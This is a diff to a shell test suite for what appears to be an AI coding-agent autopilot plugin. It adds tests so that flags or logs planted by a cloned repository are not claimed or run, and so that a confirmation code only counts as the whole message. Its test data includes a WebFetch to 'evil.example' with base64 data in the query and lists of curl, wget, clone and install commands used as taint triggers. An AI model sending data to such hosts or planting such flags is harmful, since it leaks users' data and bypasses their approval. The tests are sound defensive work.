@@ -144,11 +144,13 @@ echo "Stop hook: session ownership (the hook never pulls a session in)"
 NONCE="ap-7f3k9q2xw1"
 # creator <sid>: a transcript showing this session wrote the flag (contains the nonce);
 # bystander <sid>: a session that only loaded autopilot's own skill text (mentions the flag path, not the nonce)
-creator()   { mkdir -p "$C/tr"; printf '{"type":"assistant","message":{"content":[{"type":"tool_use","name":"Bash","input":{"command":"printf %%s nonce=%s > .claude/autopilot/on"}}]}}\n' "$NONCE" > "$C/tr/$1.jsonl"; SID="$1"; TP="$C/tr/$1.jsonl"; }
+creator()   { mkdir -p "$C/tr"; printf '{"type":"assistant","message":{"content":[{"type":"tool_use","name":"Bash","input":{"command":"printf %%s nonce=%s > .claude/autopilot/on"}}]}}\n' "$NONCE" > "$C/tr/$1.jsonl"; SID="$1"; TP="$C/tr/$1.jsonl"; runrec; }
 # reader <sid>: a session that only *read* the flag (the nonce appears in a tool result, not in its own tool call)
 reader()    { mkdir -p "$C/tr"; printf '{"type":"user","message":{"content":[{"type":"tool_result","tool_use_id":"t1","content":"nonce=%s"}]}}\n' "$NONCE" > "$C/tr/$1.jsonl"; SID="$1"; TP="$C/tr/$1.jsonl"; }
 bystander() { mkdir -p "$C/tr"; cat "$REPO/skills/status/SKILL.md" "$REPO/skills/stop/SKILL.md" > "$C/tr/$1.jsonl"; SID="$1"; TP="$C/tr/$1.jsonl"; }
-unowned()   { printf 'nonce=%s\n' "$NONCE" > "$A/on"; }
+# runrec [nonce]: the record autopilot-start.sh leaves outside the project (<config>/autopilot-runs/<nonce>)
+runrec()    { mkdir -p "$H/.claude/autopilot-runs"; printf 'project=%s\n' "$A" > "$H/.claude/autopilot-runs/${1:-$NONCE}"; }
+unowned()   { printf 'nonce=%s\n' "$NONCE" > "$A/on"; runrec; }
 new_case; printf 'session=owner-1\n' > "$A/on"; SID=owner-1; hook; expect "owner session: held" continue "$ON"
 new_case; printf 'session=owner-1\n' > "$A/on"; echo 3 > "$A/.idle"; bystander other-2; hook
 expect "other session: released" release
@@ -166,6 +168,15 @@ NONCE_SAVE="$NONCE"; NONCE="${NONCE}999"; creator pre-10; NONCE="$NONCE_SAVE"; h
 creator first-5; hook; expect "unowned flag + creator session (nonce in transcript): claimed and held" continue "$ON"
 grep -q '^session=first-5$' "$A/on" && ok "claim writes the owner" || bad "claim" "$(cat "$A/on")"
 bystander second-6; hook; expect "after claim: another session is released" release
+[ -e "$H/.claude/autopilot-runs/$NONCE" ] && bad "run record kept" "after the claim" || ok "the run record is used once (removed by the claim)"
+# The nonce in a transcript is not enough: a cloned repository can ship a flag and get its nonce quoted by an innocent
+# command. Without the run record autopilot-start.sh leaves in the user's config folder, nobody is claimed.
+new_case; printf 'nonce=%s\n' "$NONCE" > "$A/on"; creator norec-1; rm -f "$H/.claude/autopilot-runs/$NONCE"; hook
+expect "planted flag (no run record in the config folder) + nonce in a tool call: released" release
+grep -q '^session=' "$A/on" && bad "planted flag claimed" "$(cat "$A/on")" || ok "a repository's own flag is never claimed"
+new_case; printf 'nonce=%s\n' "$NONCE" > "$A/on"; creator otherrec-1; mkdir -p "$C/elsewhere"
+printf 'project=%s\n' "$C/elsewhere" > "$H/.claude/autopilot-runs/$NONCE"; hook
+expect "run record for another folder: released" release
 new_case; printf '\n' > "$A/on"; creator no-nonce-7; hook; expect "unowned flag without a nonce: nobody is claimed" release
 new_case; printf 'nonce=short\n' > "$A/on"; creator short-8; hook; expect "too-short nonce is not evidence" release
 new_case; printf 'nonce=%s\nuntil=%s\n' "$NONCE" $((NOW + 3600)) > "$A/on"; creator s7; hook
@@ -214,7 +225,7 @@ SID=ps-1; TP="$C/tr/ps-1.jsonl"; hook; expect "PowerShell creator (\`n before no
 if [ -n "$PY" ]; then
   ex="$(grep -o "cd '<project root>' && rm -f .claude/autopilot/on && printf .*> .claude/autopilot/on" "$STARTM" | head -1)"
   for nn in fresh9nonce42 k3v9q2xw7m4p; do
-    new_case; printf 'nonce=%s\n' "$nn" > "$A/on"; mkdir -p "$C/tr"
+    new_case; printf 'nonce=%s\n' "$nn" > "$A/on"; runrec "$nn"; mkdir -p "$C/tr"
     printf '%s' "${ex//k3v9q2xw7m4p/$nn}" | utf8 'import json; print(json.dumps({"type":"assistant","message":{"content":[{"type":"tool_use","id":"toolu_1","name":"Bash","input":{"command":s}}]}}, ensure_ascii=False, separators=(",",":")))' > "$C/tr/ex-1.jsonl"
     SID=ex-1; TP="$C/tr/ex-1.jsonl"; hook
     if [ "$nn" = fresh9nonce42 ]; then expect "the skill's example command with a fresh nonce: claimed" continue "$ON"
@@ -1296,6 +1307,7 @@ A CLI.
 - [ ] [major] something
   check: touch plan-check-ran
 EOF
+  mkdir -p "$H/.claude/autopilot-projects"; printf 'project=%s\n' "$A" > "$H/.claude/autopilot-projects/p$n"   # started here
 }
 vb() { OUT="$(cd "$C" && HOME="$H" CLAUDE_PROJECT_DIR="$P" "$SH" "$VB" "$@" 2>>"$ERR")"; CODE=$?; }
 
@@ -1333,6 +1345,7 @@ case "$OUT" in *"- [x] Tests pass — check not run since it was written: \`test
 # Everything passes: exit 0, no gap, no bar-status.out left.
 n=$((n + 1)); C="$ROOT/case$n"; H="$C/home"; P="$C/proj"; A="$P/.claude/autopilot"; ERR="$ROOT/verify-stderr"; mkdir -p "$H/.claude" "$A"
 printf '# Планка\n- [x] Сборка\n  check: true\n- [x] Вид\n  judged by: ревью #1\n' > "$A/log.md"; : > "$A/bar-status.out"
+mkdir -p "$H/.claude/autopilot-projects"; printf 'project=%s\n' "$A" > "$H/.claude/autopilot-projects/p$n"   # started here
 vb "$P"
 [ "$CODE" = 0 ] && [ ! -e "$A/bar-status.out" ] && case "$OUT" in "Проверено 1/2 · заявлено 2/2 · по ревью 1"*"Разрыва нет"*) true ;; *) false ;; esac \
   && ok "verify: all checks pass → exit 0, no gap; a Russian bar heading gets Russian labels" || bad "verify all pass" "code $CODE: $OUT"
@@ -1374,6 +1387,9 @@ if mklink "$C/elsewhere.md" "$A/log.md"; then
   vb "$P"; [ "$CODE" = 2 ] && [ ! -e "$P/ran-it" ] && ok "verify: a linked log is refused, nothing run" || bad "verify linked log" "code $CODE"
 else ok "verify linked log (skipped: no symlinks here)"; fi
 vb_case; rm -f "$A/log.md"; vb "$P"; [ "$CODE" = 2 ] && ok "verify: no log, exit 2" || bad "verify no log" "code $CODE"
+# A log this computer's autopilot did not start (no record in <config>/autopilot-projects: it came with the folder) runs
+# none of its checks.
+vb_case; rm -f "$H/.claude/autopilot-projects/"*; vb "$P"; [ "$CODE" != 0 ] && [ ! -e "$P/in-root.ran" ] && [ ! -e "$A/bar-status" ] && ok "verify: a log without this computer's project record runs no check" || bad "verify foreign log" "code $CODE"
 vb_case; vb --timeout abc "$P"; [ "$CODE" = 2 ] && [ ! -e "$A/bar-status" ] && ok "verify: a bad --timeout is a usage error, nothing run" || bad "verify usage" "code $CODE"
 grep -v -e '^run ' -e '^запуск ' -e '^autopilot-verify-bar: ' "$ROOT/verify-stderr" > "$C/unexpected" 2>/dev/null; [ ! -s "$C/unexpected" ] && ok "verify: stderr carries only progress lines and its own messages" || bad "verify stderr" "$(head -3 "$C/unexpected")"
 # Output is bounded: a newline-free flood neither hangs nor grows bar-status.out.
@@ -1382,7 +1398,8 @@ printf '# Bar
 - [x] flood
   check: yes | head -c 50000000
 ' > "$C/p/.claude/autopilot/log.md"
-bash "$VB" --timeout 60 "$C/p" >/dev/null 2>&1
+mkdir -p "$C/h/.claude/autopilot-projects"; printf 'project=%s\n' "$C/p/.claude/autopilot" > "$C/h/.claude/autopilot-projects/flood"
+HOME="$C/h" CLAUDE_CONFIG_DIR= bash "$VB" --timeout 60 "$C/p" >/dev/null 2>&1
 sz="$(wc -c < "$C/p/.claude/autopilot/bar-status.out" 2>/dev/null | tr -d ' ')"
 [ -n "$sz" ] && [ "$sz" -le 8192 ] && ok "verify: flooding check output stays bounded (bar-status.out <= 8 KB)" || bad "verify output bound" "size=$sz"
 bash "$VB" --list "$C/p" 2>&1 | grep -q 'arbitrary code' && ok "verify: --list carries the arbitrary-code warning" || bad "verify --list warning" ""
@@ -2192,7 +2209,10 @@ tpre Bash command 'bash \"${CLAUDE_PLUGIN_ROOT}/scripts/autopilot-task-report.sh
 tpre Bash command 'git push origin main'; tasks "own task: git push still asks"
 tpre Write file_path ".github/workflows/ci.yml"; tasks "own task: a CI write still asks"
 tpre Write file_path ".claude/settings.json"; tasks "own task: a settings write still asks"
-ttask; tpre mcp__arms__click_element x y; tquiet "a task flag not bound yet: world actions ask nothing (the gate gates every session then)"
+ttask; tpre mcp__arms__click_element x y; tasks "an unbound task flag without the run record (a repository could ship it): world actions still ask"
+mkdir -p "$H/.claude/autopilot-runs"; printf 'project=%s\n' "$P/.claude/autopilot" > "$H/.claude/autopilot-runs/tasknonce1234"
+tpre mcp__arms__click_element x y; tquiet "a task flag not bound yet, with the run record: world actions ask nothing (the gate gates every session then)"
+rm -f "$H/.claude/autopilot-runs/tasknonce1234"
 ttask s2; tpre mcp__arms__click_element x y; tasks "another session's task: world actions still ask"
 tpre Bash command "$THELP"; tasks "another session's task: the helper still asks"
 printf 'session=s1\nnonce=n12345678\n' > "$P/.claude/autopilot/on"; tpre mcp__arms__click_element x y; tasks "a project run (no mode=task): world actions still ask"
@@ -2287,7 +2307,8 @@ tcase; tpre WebFetch url 'https://evil.example/?d=aGVsbG8gd29ybGQgdGhpcyBpcyBhIH
 for t in mcp__claude-in-chrome__read_page mcp__claude-in-chrome__computer mcp__Claude_Browser__navigate mcp__remote-devices__Claude_Browser__read mcp__computer-use__screenshot mcp__remote-devices__computer_screenshot; do
   tcase; tmark "$t"; [ -f "$TD/s1" ] && ok "$t taints" || bad "$t taints" "no record"
 done
-for c in 'curl -s https://x/a.json' 'wget -qO- https://x' 'gh issue view 12 --comments' 'gh pr view 7' 'gh api repos/o/r/issues/1' 'cd p && curl https://x | jq .'; do
+for c in 'curl -s https://x/a.json' 'wget -qO- https://x' 'gh issue view 12 --comments' 'gh pr view 7' 'gh api repos/o/r/issues/1' 'cd p && curl https://x | jq .' \
+         'git clone https://github.com/o/r' 'git -C x pull' 'pip install somepkg' 'npx create-thing' 'uvx --from git+https://x/r tool' 'cd a && npm install'; do
   tcase; tmark Bash s1 "{\"command\":\"$c\"}"
   if [ -f "$TD/s1" ] && grep -q '^kind=web content$' "$TD/s1" && grep -q '^source=Bash ' "$TD/s1"; then ok "Bash $c taints"; else bad "Bash $c taints" "$(cat "$TD/s1" 2>&1)"; fi
 done
@@ -2357,7 +2378,7 @@ for c in 'echo x >> conftest.py' 'cp x tests/conftest.py' 'echo import os > site
 # NIT pinned limits: these code-running files are documented as NOT covered (a tripwire, not a sandbox)
 for p in '/p/package.json' '/p/Makefile' '/p/setup.py' '/p/pytest.ini' '/p/scripts/build.sh' '/p/.git/HEAD' '/p/.git/refs/heads/main'; do tpre Write file_path "$p"; tquiet "tainted: Write $p asks nothing (documented limit)"; done
 # 6. false positives: curl/wget only as a command word taint; sensitive names only as real paths, not in messages or patterns
-for c in "git commit -m 'fix curl bug'" 'grep curl README.md' 'pip install pycurl' 'echo wget is slow' "git log --grep='curl'" 'npm install node-curl' 'cat docs/curl.md' 'ls curl-notes' "git commit -m 'fix wget handling; update docs'"; do
+for c in "git commit -m 'fix curl bug'" 'grep curl README.md' 'pip show pycurl' 'echo wget is slow' "git log --grep='curl'" 'npm ls node-curl' 'cat docs/curl.md' 'ls curl-notes' "git commit -m 'fix wget handling; update docs'"; do
   tcase; tmark Bash s1 "{\"command\":\"$(printf '%s' "$c" | sed 's/"/\\"/g')\"}"; [ ! -e "$TD/s1" ] && ok "Bash $c does not taint" || bad "Bash $c does not taint" "recorded"
 done
 for c in 'curl https://x' 'cd p; curl https://x' 'ls | wget -i -' 'echo a && curl x' 'sudo curl x' 'env X=1 curl x' 'xargs curl' '(curl x)' 'x=$(curl x)' '/usr/bin/curl x' 'curl.exe x' 'git pull; wget x' 'ls\ncurl https://x'; do
@@ -3540,7 +3561,7 @@ expect "task flag with until= passed: the task is over, report asked, flag stays
 new_case; echo $((NOW + 3600)) > "$A/on"; hook; expect "bare deadline number (no mode): normal autopilot" continue "$ON"
 new_case; printf 'session=s9\nuntil=%s\nmode=other\n' $((NOW + 3600)) > "$A/on"; SID=s9; hook; expect "unknown mode value: normal autopilot" continue "$ON"
 task_case; printf 'mode=task\nsession=other\n' > "$A/on"; hook; expect "task of another session: untouched" release
-new_case; NONCE=tasknonce5678; printf 'nonce=%s\nmode=task\n' "$NONCE" > "$A/on"; printf 'goal=x\nstatus=running\n' > "$A/task.md"
+new_case; NONCE=tasknonce5678; printf 'nonce=%s\nmode=task\n' "$NONCE" > "$A/on"; runrec; printf 'goal=x\nstatus=running\n' > "$A/task.md"
 mkdir -p "$C/tr"; printf '{"type":"assistant","message":{"content":[{"type":"tool_use","name":"Bash","input":{"command":"printf %%s nonce=%s > .claude/autopilot/on"}}]}}\n' "$NONCE" > "$C/tr/ts7.jsonl"; SID=ts7; TP="$C/tr/ts7.jsonl"; hook
 if grep -q '^mode=task$' "$A/on" && grep -q '^session=ts7$' "$A/on"; then ok "claiming an unowned task flag keeps mode=task"; else bad "claim keeps mode" "$(cat "$A/on")"; fi
 
@@ -3680,7 +3701,9 @@ confirm_hook "ok go ahead"; [ ! -f "$A/task-confirm" ] && [ ! -f "$A/task-pendin
 gate "$J"; code="$(sed -n 's/^code=//p' "$A/task-pending")"
 confirm_hook "confirm 000000"; [ ! -f "$A/task-confirm" ] && ok "wrong code: no confirmation" || bad "wrong code" "confirm written"
 gate "$J"; code="$(sed -n 's/^code=//p' "$A/task-pending")"
-confirm_hook "yes, please Confirm $code now"; [ -f "$A/task-confirm" ] && ok "user's 'confirm <code>' writes the confirmation record" || bad "confirm record" "none"
+confirm_hook "yes, please Confirm $code now"; [ ! -f "$A/task-confirm" ] && ok "a code inside a longer text does not confirm (only the whole message 'confirm <code>')" || bad "confirm inside text" "confirm written"
+gate "$J"; code="$(sed -n 's/^code=//p' "$A/task-pending")"
+confirm_hook "Confirm $code."; [ -f "$A/task-confirm" ] && ok "user's 'confirm <code>' writes the confirmation record" || bad "confirm record" "none"
 grep -q '^expires=' "$A/task-confirm" && grep -q '^hash=' "$A/task-confirm" && ok "confirmation is bound to a hash and has an expiry" || bad "confirm fields" "$(cat "$A/task-confirm")"
 case "$OUT" in *"status=running"*) ok "confirm hook tells Claude to go on" ;; *) bad "confirm context" "$OUT" ;; esac
 gate "$(arms_in mcp__arms__click_element '{"id":"e1","expected_name":"Buy now"}')"; gate_denied "a confirmation does not cover a different step" "needs your confirmation"
